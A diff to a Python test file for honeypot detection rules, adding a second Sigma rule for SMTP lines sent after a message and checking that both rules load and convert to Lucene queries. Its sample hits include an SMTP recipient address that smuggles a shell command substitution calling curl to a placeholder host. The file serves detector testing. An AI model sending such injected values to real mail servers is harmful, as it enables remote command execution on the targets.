@@ -16,6 +16,7 @@ spec.loader.exec_module(feeds)
 HAS_SIGMA = importlib.util.find_spec("sigma") is not None
 
 RULE = HERE.parent / "sigma-rules" / "smtp_address_command_substitution.yml"
+AFTER = HERE.parent / "sigma-rules" / "smtp_line_after_message.yml"
 
 HITS = (
     'rcpt to: <"a$(curl${ifs}probe.example.net)"@example.org>',
@@ -46,10 +47,9 @@ class MailRuleTest(unittest.TestCase):
 
     def test_the_rule_is_loaded_and_installed(self):
         rules = feeds.load_rules("/nonexistent", Urf())
-        self.assertIn(
-            ("apiary_repo", RULE.name, "apiary/custom"),
-            [(package, name, origin) for package, name, _, origin in rules],
-        )
+        loaded = [(package, name, origin) for package, name, _, origin in rules]
+        for rule in (RULE, AFTER):
+            self.assertIn(("apiary_repo", rule.name, "apiary/custom"), loaded)
         installer = (HERE.parent / "install-upstream-feeds.sh").read_text()
         self.assertIn('"$here"/sigma-rules/*.yml', installer)
 
@@ -62,15 +62,25 @@ class MailRuleTest(unittest.TestCase):
             self.assertFalse(any(p in line for p in patterns), line)
 
     @unittest.skipUnless(HAS_SIGMA, "pySigma is only in the Sigma image")
-    def test_the_rule_converts_for_the_recorded_line(self):
-        from sigma.backends.elasticsearch import LuceneBackend
-        from sigma.collection import SigmaCollection
+    def test_the_rules_convert_for_the_recorded_fields(self):
+        self.assertEqual(
+            convert(RULE),
+            r"honeypot.event:envelope AND (process.command_line:(*$\(* OR *$\{* OR *`*))",
+        )
+        after = convert(AFTER)
+        self.assertIn("honeypot.event:unknown\\-command", after)
+        self.assertIn("honeypot.after_message:true", after)
+        self.assertIn("NOT (process.command_line:(help* OR ", after)
 
-        rule = SigmaCollection.from_yaml(RULE.read_text()).rules[0]
-        target = feeds.targets_for({"product": "apiary", "service": "smtp"})[0]
-        backend = LuceneBackend(processing_pipeline=feeds.pipeline_for(target))
-        query = backend.convert_rule(rule)[0]
-        self.assertEqual(query, r"process.command_line:(*$\(* OR *$\{* OR *`*)")
+
+def convert(path):
+    from sigma.backends.elasticsearch import LuceneBackend
+    from sigma.collection import SigmaCollection
+
+    rule = SigmaCollection.from_yaml(path.read_text()).rules[0]
+    target = feeds.targets_for({"product": "apiary", "service": "smtp"})[0]
+    backend = LuceneBackend(processing_pipeline=feeds.pipeline_for(target))
+    return backend.convert_rule(rule)[0]
 
 
 if __name__ == "__main__":
